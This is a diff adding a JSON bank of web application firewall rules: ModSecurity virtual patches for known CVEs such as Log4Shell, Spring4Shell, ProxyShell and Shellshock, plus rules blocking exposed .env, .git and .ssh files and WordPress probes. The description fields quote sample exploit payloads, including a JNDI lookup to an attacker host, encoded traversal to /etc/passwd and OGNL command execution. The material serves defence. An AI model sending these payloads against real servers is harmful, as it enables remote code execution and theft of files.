@@ -1,0 +1,1064 @@
+{
+ "format": "argon-waf-rules-bank",
+ "version": 1,
+ "published": "2026-12-07T07:59:22Z",
+ "entries": [
+  {
+   "id": "cve-2021-44228-log4shell",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Log4Shell - Apache Log4j JNDI injection (CVE-2021-44228)",
+   "summary": "Blocks ${jndi:...} lookups and their obfuscated forms in the URL, headers, cookies and body.",
+   "details": "<p>Vulnerable Log4j 2 versions evaluate <code>${jndi:ldap://attacker/x}</code> in any logged string, giving attackers remote code execution. Scanners still spray this payload in every header. The OWASP CRS detects it at paranoia level 1 (rule 944150); this rule adds a cheaper early block that also catches common obfuscations such as <code>${${lower:j}ndi:</code> and <code>${::-j}</code>.</p>",
+   "fp": "Very low. Legitimate traffic almost never contains \"${\" followed by jndi/env/lower/upper.",
+   "refs": [
+    {
+     "t": "CVE-2021-44228 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2021-44228"
+    },
+    {
+     "t": "Apache Log4j security page",
+     "u": "https://logging.apache.org/log4j/2.x/security.html"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "Log4Shell JNDI lookup (CVE-2021-44228)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_LINE|ARGS|ARGS_NAMES|REQUEST_HEADERS|REQUEST_COOKIES|REQUEST_BODY \"@rx (?i)\\$\\{[^}]{0,40}(?:jndi|\\$\\{|lower:|upper:|env:|sys:|java:|base64:|::-)\" \"id:10001,phase:2,deny,status:403,t:none,t:urlDecodeUni,log,msg:'Log4Shell JNDI lookup (CVE-2021-44228)',tag:'castilo-bank',tag:'attack-rce',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2022-22965-spring4shell",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Spring4Shell - Spring Framework class.module (CVE-2022-22965)",
+   "summary": "Blocks parameter names that walk into class.module.classLoader, the Spring4Shell data-binding exploit.",
+   "details": "<p>Spring MVC/WebFlux on JDK 9+ allowed request parameters such as <code>class.module.classLoader.resources.context.parent.pipeline.first.pattern</code> to rewrite Tomcat logging and drop a web shell.</p>",
+   "fp": "None for normal applications - no legitimate form field is called class.module.*.",
+   "refs": [
+    {
+     "t": "CVE-2022-22965 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2022-22965"
+    },
+    {
+     "t": "Spring advisory",
+     "u": "https://spring.io/security/cve-2022-22965"
+    }
+   ],
+   "rule": {
+    "name": "Spring4Shell classLoader binding (CVE-2022-22965)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule ARGS_NAMES|REQUEST_BODY \"@rx (?i)class\\.(?:module|classloader)\\b\" \"id:10002,phase:2,deny,status:403,t:none,log,msg:'Spring4Shell class.module binding (CVE-2022-22965)',tag:'castilo-bank',tag:'attack-java',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2021-41773-apache-traversal",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Apache HTTP Server 2.4.49/2.4.50 path traversal (CVE-2021-41773, CVE-2021-42013)",
+   "summary": "Blocks encoded dot-segments such as /.%2e/ and %%32%65 used to escape the web root.",
+   "details": "<p>Apache 2.4.49 and 2.4.50 normalised encoded dots incorrectly, so <code>/cgi-bin/.%2e/.%2e/etc/passwd</code> read files or executed commands. Attack traffic still targets these paths daily.</p>",
+   "fp": "Very low.",
+   "refs": [
+    {
+     "t": "CVE-2021-41773 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2021-41773"
+    },
+    {
+     "t": "CVE-2021-42013 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2021-42013"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "Encoded dot-segment traversal (CVE-2021-41773/42013)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_URI_RAW \"@rx (?i)(?:\\.%2e|%2e\\.|%2e%2e|%%32%65|%u002e)(?:/|%2f)\" \"id:10003,phase:1,deny,status:403,t:none,log,msg:'Encoded path traversal (CVE-2021-41773/42013)',tag:'castilo-bank',tag:'attack-lfi',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2022-26134-confluence-ognl",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Atlassian Confluence OGNL injection in the URL path (CVE-2022-26134)",
+   "summary": "Blocks ${...} expressions (also URL-encoded) in the request path.",
+   "details": "<p>Unauthenticated attackers placed an OGNL expression directly in the URL, e.g. <code>/%24%7B%40java.lang.Runtime%40getRuntime().exec(...)%7D/</code>. A URL path never needs <code>${</code>, so this rule is safe for any site.</p>",
+   "fp": "None expected.",
+   "refs": [
+    {
+     "t": "CVE-2022-26134 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2022-26134"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "OGNL expression in URL path (CVE-2022-26134)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_URI_RAW \"@rx (?i)(?:\\$|%24)(?:\\{|%7b)\" \"id:10004,phase:1,deny,status:403,t:none,log,msg:'Expression injection in URL (CVE-2022-26134)',tag:'castilo-bank',tag:'attack-injection-generic',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2023-22515-confluence-setup",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Atlassian Confluence broken access control (CVE-2023-22515)",
+   "summary": "Blocks the bootstrapStatusProvider parameter used to re-open the setup wizard and create admin accounts.",
+   "details": "<p>Attackers sent <code>/server-info.action?bootstrapStatusProvider.applicationConfig.setupComplete=false</code> and then created a new administrator through the setup pages.</p>",
+   "fp": "None.",
+   "refs": [
+    {
+     "t": "CVE-2023-22515 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2023-22515"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "Confluence setupComplete reset (CVE-2023-22515)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_URI|ARGS_NAMES \"@rx (?i)bootstrapStatusProvider\\.applicationConfig\" \"id:10005,phase:1,deny,status:403,t:none,log,msg:'Confluence setup reset (CVE-2023-22515)',tag:'castilo-bank',tag:'attack-generic',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2017-9841-phpunit",
+   "cat": "Virtual patches (CVE)",
+   "sev": "high",
+   "title": "PHPUnit eval-stdin.php remote code execution (CVE-2017-9841)",
+   "summary": "Blocks requests for eval-stdin.php - one of the most scanned paths on the internet.",
+   "details": "<p>Projects that deploy the <code>vendor/</code> folder publicly expose <code>vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php</code>, which executes the request body as PHP.</p>",
+   "fp": "None - the file must never be reachable on a production site.",
+   "refs": [
+    {
+     "t": "CVE-2017-9841 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2017-9841"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "PHPUnit eval-stdin.php (CVE-2017-9841)",
+    "kind": "block_path",
+    "action": "deny",
+    "params": {
+     "paths": "/eval-stdin.php\n/phpunit/",
+     "match": "contains"
+    }
+   }
+  },
+  {
+   "id": "cve-2021-3129-laravel-ignition",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Laravel Ignition debug RCE (CVE-2021-3129)",
+   "summary": "Blocks the Ignition debug endpoints that allowed remote code execution when debug mode was left on.",
+   "details": "<p>Laravel sites with <code>APP_DEBUG=true</code> and Ignition &lt; 2.5.2 exposed <code>/_ignition/execute-solution</code>, abused for remote code execution.</p>",
+   "fp": "None in production.",
+   "refs": [
+    {
+     "t": "CVE-2021-3129 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2021-3129"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "Laravel Ignition endpoints (CVE-2021-3129)",
+    "kind": "block_path",
+    "action": "deny",
+    "params": {
+     "paths": "/_ignition/",
+     "match": "prefix"
+    }
+   }
+  },
+  {
+   "id": "cve-2019-19781-citrix",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Citrix ADC / Gateway path traversal (CVE-2019-19781)",
+   "summary": "Blocks /vpn/../vpns/ traversal used to reach Perl scripts on Citrix appliances.",
+   "details": "<p>Even if no Citrix appliance sits behind this WAF, blocking the probe stops scanners from fingerprinting your network.</p>",
+   "fp": "None.",
+   "refs": [
+    {
+     "t": "CVE-2019-19781 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2019-19781"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "Citrix /vpns/ traversal (CVE-2019-19781)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_URI_RAW \"@rx (?i)/vpns?/(?:\\.\\.|%2e%2e)(?:/|%2f)\" \"id:10008,phase:1,deny,status:403,t:none,log,msg:'Citrix traversal (CVE-2019-19781)',tag:'castilo-bank',tag:'attack-lfi',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2020-5902-f5-tmui",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "F5 BIG-IP TMUI traversal (CVE-2020-5902)",
+   "summary": "Blocks the ..; trick used to reach the BIG-IP management interface.",
+   "details": "<p>Requests such as <code>/tmui/login.jsp/..;/tmui/locallb/workspace/fileRead.jsp</code> bypassed authentication.</p>",
+   "fp": "None.",
+   "refs": [
+    {
+     "t": "CVE-2020-5902 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2020-5902"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "F5 TMUI ..; traversal (CVE-2020-5902)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_URI_RAW \"@rx (?i)\\.\\.;/\" \"id:10009,phase:1,deny,status:403,t:none,log,msg:'Semicolon path traversal (CVE-2020-5902)',tag:'castilo-bank',tag:'attack-lfi',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2021-34473-proxyshell",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Microsoft Exchange ProxyShell (CVE-2021-34473)",
+   "summary": "Blocks autodiscover.json requests that smuggle a path to PowerShell, MAPI or EWS.",
+   "details": "<p>ProxyShell abused <code>/autodiscover/autodiscover.json?@evil.com/mapi/nspi</code> to reach back-end endpoints without authentication. Apply to Exchange / Outlook-on-the-web sites.</p>",
+   "fp": "None for Exchange; not needed for other sites.",
+   "refs": [
+    {
+     "t": "CVE-2021-34473 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2021-34473"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "Exchange ProxyShell autodiscover (CVE-2021-34473)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_URI \"@rx (?i)/autodiscover/autodiscover\\.json.*(?:powershell|/mapi/|/ews/|@)\" \"id:10010,phase:1,deny,status:403,t:none,log,msg:'Exchange ProxyShell (CVE-2021-34473)',tag:'castilo-bank',tag:'attack-generic',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2024-21887-ivanti",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Ivanti Connect Secure auth bypass + command injection (CVE-2023-46805, CVE-2024-21887)",
+   "summary": "Blocks traversal out of /api/v1/totp/user-backup-code and /api/v1/cav/client/status.",
+   "details": "<p>The exploit chain requested <code>/api/v1/totp/user-backup-code/../../license/keys-status/;command</code>. Apply in front of Ivanti / Pulse Secure portals.</p>",
+   "fp": "None.",
+   "refs": [
+    {
+     "t": "CVE-2023-46805 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2023-46805"
+    },
+    {
+     "t": "CVE-2024-21887 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2024-21887"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "Ivanti API traversal (CVE-2023-46805 / CVE-2024-21887)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_URI_RAW \"@rx (?i)/api/v1/(?:totp/user-backup-code|cav/client/status)/(?:\\.\\.|%2e%2e)\" \"id:10011,phase:1,deny,status:403,t:none,log,msg:'Ivanti API traversal (CVE-2024-21887)',tag:'castilo-bank',tag:'attack-rce',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2025-29927-nextjs",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Next.js middleware authorization bypass (CVE-2025-29927)",
+   "summary": "Blocks requests carrying the internal x-middleware-subrequest header.",
+   "details": "<p>Next.js trusted the internal <code>x-middleware-subrequest</code> header, so adding it skipped middleware - including authentication and redirects. Clients never need to send this header.</p>",
+   "fp": "None from browsers; only internal Next.js sub-requests use it and they do not pass through the WAF.",
+   "refs": [
+    {
+     "t": "CVE-2025-29927 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2025-29927"
+    },
+    {
+     "t": "Next.js advisory",
+     "u": "https://github.com/vercel/next.js/security/advisories/GHSA-f82v-jwr5-mffw"
+    }
+   ],
+   "rule": {
+    "name": "Next.js x-middleware-subrequest (CVE-2025-29927)",
+    "kind": "block_header",
+    "action": "deny",
+    "params": {
+     "header": "X-Middleware-Subrequest",
+     "pattern": "."
+    }
+   }
+  },
+  {
+   "id": "cve-2024-4577-php-cgi",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "PHP-CGI argument injection (CVE-2024-4577, CVE-2012-1823)",
+   "summary": "Blocks query strings that pass -d allow_url_include / auto_prepend_file options to php-cgi.",
+   "details": "<p>On Windows (CVE-2024-4577) a soft hyphen <code>%AD</code> is turned into \"-\", and on old Linux php-cgi (CVE-2012-1823) a plain \"-d\" works: <code>?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input</code>.</p>",
+   "fp": "None.",
+   "refs": [
+    {
+     "t": "CVE-2024-4577 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2024-4577"
+    },
+    {
+     "t": "CVE-2012-1823 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2012-1823"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "PHP-CGI -d argument injection (CVE-2024-4577)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule QUERY_STRING \"@rx (?i)(?:^|\\+|%20|&)(?:%ad|-|%2d)d(?:\\+|%20)+(?:allow_url_include|auto_prepend_file|auto_append_file|safe_mode|disable_functions)\" \"id:10013,phase:1,deny,status:403,t:none,log,msg:'PHP-CGI argument injection (CVE-2024-4577)',tag:'castilo-bank',tag:'attack-php',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2017-5638-struts",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Apache Struts OGNL in Content-Type (CVE-2017-5638)",
+   "summary": "Blocks OGNL expressions (%{...} / ${...}) in Content-Type and Content-Disposition headers.",
+   "details": "<p>The Equifax breach exploit: an OGNL expression in the Content-Type header executed commands on Struts 2 servers.</p>",
+   "fp": "None - valid Content-Type values never contain %{ or ${.",
+   "refs": [
+    {
+     "t": "CVE-2017-5638 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2017-5638"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "Struts OGNL Content-Type (CVE-2017-5638)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_HEADERS:Content-Type|REQUEST_HEADERS:Content-Disposition \"@rx [%$]\\{\" \"id:10014,phase:1,deny,status:403,t:none,log,msg:'Struts OGNL in header (CVE-2017-5638)',tag:'castilo-bank',tag:'attack-java',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2014-6271-shellshock",
+   "cat": "Virtual patches (CVE)",
+   "sev": "high",
+   "title": "Shellshock - Bash function definition in headers (CVE-2014-6271)",
+   "summary": "Blocks header values starting with \"() {\", which old CGI setups pass to Bash.",
+   "details": "<p>Old CGI scripts exported headers as environment variables; Bash executed anything after a function definition such as <code>() { :; }; /bin/id</code>.</p>",
+   "fp": "None.",
+   "refs": [
+    {
+     "t": "CVE-2014-6271 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2014-6271"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "Shellshock header (CVE-2014-6271)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_HEADERS|REQUEST_COOKIES \"@rx ^\\(\\s*\\)\\s*\\{\" \"id:10015,phase:1,deny,status:403,t:none,log,msg:'Shellshock function definition (CVE-2014-6271)',tag:'castilo-bank',tag:'attack-rce',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "cve-2018-7600-drupalgeddon2",
+   "cat": "Virtual patches (CVE)",
+   "sev": "critical",
+   "title": "Drupalgeddon 2 - Drupal Form API render arrays (CVE-2018-7600)",
+   "summary": "Blocks #post_render / #lazy_builder / #markup render-array keys in parameters.",
+   "details": "<p>Drupal 7 and 8 accepted render arrays from request parameters such as <code>mail[#post_render][]=exec</code>, leading to remote code execution.</p>",
+   "fp": "None for normal forms.",
+   "refs": [
+    {
+     "t": "CVE-2018-7600 (NVD)",
+     "u": "https://nvd.nist.gov/vuln/detail/CVE-2018-7600"
+    },
+    {
+     "t": "CISA Known Exploited Vulnerabilities",
+     "u": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog"
+    }
+   ],
+   "rule": {
+    "name": "Drupalgeddon2 render arrays (CVE-2018-7600)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule ARGS_NAMES|ARGS|REQUEST_BODY \"@rx (?i)(?:#|%23)(?:post_render|pre_render|lazy_builder|access_callback|markup)\" \"id:10016,phase:2,deny,status:403,t:none,log,msg:'Drupal render array injection (CVE-2018-7600)',tag:'castilo-bank',tag:'attack-php',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "exposure-dotfiles",
+   "cat": "Sensitive file exposure",
+   "sev": "high",
+   "title": "Hide .env, .git and other hidden files",
+   "summary": "Blocks hidden files and folders such as .env, .git/, .svn/, .aws/, .ssh/, .htpasswd anywhere in the path. /.well-known stays reachable (needed for certificates).",
+   "details": "<p>Leaked <code>.env</code> files expose database passwords and API keys; a reachable <code>.git/</code> folder lets anyone download your source code. Bots request these paths constantly.</p>",
+   "fp": "None - /.well-known/ (Let's Encrypt, security.txt) is not affected.",
+   "refs": [
+    {
+     "t": "OWASP: Review old, backup and unreferenced files",
+     "u": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/02-Configuration_and_Deployment_Management_Testing/04-Review_Old_Backup_and_Unreferenced_Files_for_Sensitive_Information"
+    }
+   ],
+   "rule": {
+    "name": "Hidden files (.env, .git, .ssh ...)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_FILENAME \"@rx (?i)/\\.(?:env|git|svn|hg|bzr|ds_store|aws|ssh|htpasswd|htaccess|npmrc|pypirc|docker|idea|vscode|bash_history|config)(?:/|$|\\.)\" \"id:10101,phase:1,deny,status:403,t:none,log,msg:'Hidden file or VCS folder requested',tag:'castilo-bank',tag:'attack-disclosure',severity:'ERROR'\""
+    }
+   }
+  },
+  {
+   "id": "exposure-backups",
+   "cat": "Sensitive file exposure",
+   "sev": "high",
+   "title": "Block backup and database dump files",
+   "summary": "Blocks .bak, .old, .orig, .swp, .sql, .sql.gz, .dump, .sqlite and editor backup files (file~).",
+   "details": "<p>Copies like <code>config.php.bak</code> or <code>db.sql.gz</code> are served as plain downloads and leak secrets. Archives (.zip, .tar.gz) are not included because many sites offer them legitimately - add them with your own rule if you never serve archives.</p>",
+   "fp": "Low. Sites that publish .sql files on purpose (rare) should not use this rule.",
+   "refs": [
+    {
+     "t": "OWASP WSTG - backup files",
+     "u": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/02-Configuration_and_Deployment_Management_Testing/04-Review_Old_Backup_and_Unreferenced_Files_for_Sensitive_Information"
+    }
+   ],
+   "rule": {
+    "name": "Backup / dump files",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_FILENAME \"@rx (?i)(?:\\.(?:bak|backup|old|orig|save|swp|swo|tmp|sql|sql\\.gz|sql\\.zip|dump|sqlite3?|db)|~)$\" \"id:10102,phase:1,deny,status:403,t:none,log,msg:'Backup or dump file requested',tag:'castilo-bank',tag:'attack-disclosure',severity:'ERROR'\""
+    }
+   }
+  },
+  {
+   "id": "exposure-project-files",
+   "cat": "Sensitive file exposure",
+   "sev": "medium",
+   "title": "Block project and build files",
+   "summary": "Blocks composer.json/lock, package.json, yarn.lock, docker-compose.yml, Dockerfile, web.config and similar.",
+   "details": "<p>These files reveal exact library versions (making it easy to pick a working exploit) and sometimes credentials.</p>",
+   "fp": "Low. A JavaScript app that fetches /package.json at run time would break - rare.",
+   "refs": [
+    {
+     "t": "OWASP Core Rule Set",
+     "u": "https://coreruleset.org/docs/"
+    }
+   ],
+   "rule": {
+    "name": "Project / build files",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_FILENAME \"@rx (?i)/(?:composer\\.(?:json|lock)|package(?:-lock)?\\.json|yarn\\.lock|pnpm-lock\\.yaml|docker-compose\\.ya?ml|dockerfile|web\\.config|gemfile(?:\\.lock)?|requirements\\.txt|\\.gitlab-ci\\.yml|wp-config\\.php)$\" \"id:10103,phase:1,deny,status:403,t:none,log,msg:'Project file requested',tag:'castilo-bank',tag:'attack-disclosure',severity:'ERROR'\""
+    }
+   }
+  },
+  {
+   "id": "exposure-phpinfo-status",
+   "cat": "Sensitive file exposure",
+   "sev": "medium",
+   "title": "Block phpinfo and server-status pages",
+   "summary": "Blocks /phpinfo.php, /info.php, /test.php, /server-status and /server-info.",
+   "details": "<p>These diagnostic pages show paths, versions, environment variables and live requests of other users.</p>",
+   "fp": "None on production sites.",
+   "refs": [
+    {
+     "t": "OWASP WSTG - fingerprinting",
+     "u": "https://owasp.org/www-project-web-security-testing-guide/"
+    }
+   ],
+   "rule": {
+    "name": "phpinfo / server-status pages",
+    "kind": "block_path",
+    "action": "deny",
+    "params": {
+     "paths": "/phpinfo.php\n/info.php\n/test.php\n/server-status\n/server-info",
+     "match": "exact"
+    }
+   }
+  },
+  {
+   "id": "exposure-actuator",
+   "cat": "Sensitive file exposure",
+   "sev": "high",
+   "title": "Hide Spring Boot Actuator and Jolokia",
+   "summary": "Blocks /actuator (env, heapdump, configprops …) and /jolokia.",
+   "details": "<p><code>/actuator/heapdump</code> and <code>/actuator/env</code> leak passwords and session tokens; Jolokia can lead to code execution.</p>",
+   "fp": "Monitoring systems that read /actuator/health through the WAF will be blocked - give them a Trusted IP instead.",
+   "refs": [
+    {
+     "t": "Spring Boot - securing actuator endpoints",
+     "u": "https://docs.spring.io/spring-boot/reference/actuator/endpoints.html"
+    }
+   ],
+   "rule": {
+    "name": "Spring Boot Actuator / Jolokia",
+    "kind": "block_path",
+    "action": "deny",
+    "params": {
+     "paths": "/actuator\n/jolokia",
+     "match": "prefix"
+    }
+   }
+  },
+  {
+   "id": "exposure-db-admin",
+   "cat": "Sensitive file exposure",
+   "sev": "medium",
+   "title": "Block database admin tool probes (phpMyAdmin, Adminer)",
+   "summary": "Blocks /phpmyadmin, /pma, /myadmin, /adminer.php and similar.",
+   "details": "<p>Bots try thousands of variants of these paths looking for an unprotected database admin page.</p>",
+   "fp": "Do not use on a site where you really publish phpMyAdmin (better: never publish it).",
+   "refs": [
+    {
+     "t": "OWASP Core Rule Set",
+     "u": "https://coreruleset.org/docs/"
+    }
+   ],
+   "rule": {
+    "name": "phpMyAdmin / Adminer probes",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_FILENAME \"@rx (?i)^/(?:phpmyadmin|pma|myadmin|mysqladmin|sqladmin|dbadmin|adminer)(?:[0-9._-]*)(?:/|\\.php|$)\" \"id:10106,phase:1,deny,status:403,t:none,log,msg:'Database admin tool probe',tag:'castilo-bank',tag:'attack-reputation-scanner',severity:'WARNING'\""
+    }
+   }
+  },
+  {
+   "id": "wp-xmlrpc",
+   "cat": "WordPress",
+   "sev": "high",
+   "title": "Block WordPress xmlrpc.php",
+   "summary": "xmlrpc.php allows hundreds of password guesses in one request (system.multicall) and pingback DDoS.",
+   "details": "<p>Disable it unless you use the old WordPress mobile app or Jetpack features that need it.</p>",
+   "fp": "Jetpack and some remote-publishing tools use xmlrpc.php.",
+   "refs": [
+    {
+     "t": "WordPress hardening",
+     "u": "https://developer.wordpress.org/advanced-administration/security/hardening/"
+    }
+   ],
+   "rule": {
+    "name": "WordPress xmlrpc.php",
+    "kind": "block_path",
+    "action": "deny",
+    "params": {
+     "paths": "/xmlrpc.php",
+     "match": "exact"
+    }
+   }
+  },
+  {
+   "id": "wp-user-enum",
+   "cat": "WordPress",
+   "sev": "medium",
+   "title": "Stop WordPress user enumeration",
+   "summary": "Blocks ?author=N and /wp-json/wp/v2/users, which reveal login names for brute-force attacks.",
+   "details": "<p>Knowing the user names halves the work of a password attack.</p>",
+   "fp": "Themes that link to author archives by numeric id (?author=2) - pretty permalinks /author/name/ still work.",
+   "refs": [
+    {
+     "t": "WordPress hardening",
+     "u": "https://developer.wordpress.org/advanced-administration/security/hardening/"
+    }
+   ],
+   "rule": {
+    "name": "WordPress user enumeration",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule ARGS:author \"@rx ^[0-9]+$\" \"id:10202,phase:2,deny,status:403,t:none,log,msg:'WordPress user enumeration (?author=)',tag:'castilo-bank',tag:'attack-reputation-scanner',severity:'WARNING'\"\nSecRule REQUEST_FILENAME \"@rx (?i)^/wp-json/wp/v2/users\" \"id:10203,phase:1,deny,status:403,t:none,log,msg:'WordPress user enumeration (REST)',tag:'castilo-bank',tag:'attack-reputation-scanner',severity:'WARNING'\""
+    }
+   }
+  },
+  {
+   "id": "wp-uploads-php",
+   "cat": "WordPress",
+   "sev": "critical",
+   "title": "No PHP execution in uploads",
+   "summary": "Blocks any request for a .php / .phtml / .phar file under /wp-content/uploads/.",
+   "details": "<p>The uploads folder should only hold media. A PHP file there is almost always a web shell planted through a vulnerable plugin.</p>",
+   "fp": "None.",
+   "refs": [
+    {
+     "t": "WordPress hardening",
+     "u": "https://developer.wordpress.org/advanced-administration/security/hardening/"
+    }
+   ],
+   "rule": {
+    "name": "PHP in /wp-content/uploads",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_FILENAME \"@rx (?i)/wp-content/uploads/.*\\.(?:php[0-9]?|phtml|phar|pht)$\" \"id:10204,phase:1,deny,status:403,t:none,log,msg:'PHP file in uploads folder',tag:'castilo-bank',tag:'attack-php',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "wp-sensitive-files",
+   "cat": "WordPress",
+   "sev": "high",
+   "title": "Block direct access to WordPress internals",
+   "summary": "Blocks wp-config.php, install.php/upgrade.php, readme.html, license.txt and debug.log.",
+   "details": "<p>These files leak version numbers or, if misconfigured, secrets; the installer can be abused on half-installed sites.</p>",
+   "fp": "Run updates of WordPress core from wp-admin as usual - not affected.",
+   "refs": [
+    {
+     "t": "WordPress hardening",
+     "u": "https://developer.wordpress.org/advanced-administration/security/hardening/"
+    }
+   ],
+   "rule": {
+    "name": "WordPress internal files",
+    "kind": "block_path",
+    "action": "deny",
+    "params": {
+     "paths": "/wp-config.php\n/wp-admin/install.php\n/wp-admin/setup-config.php\n/readme.html\n/license.txt\n/wp-content/debug.log",
+     "match": "exact"
+    }
+   }
+  },
+  {
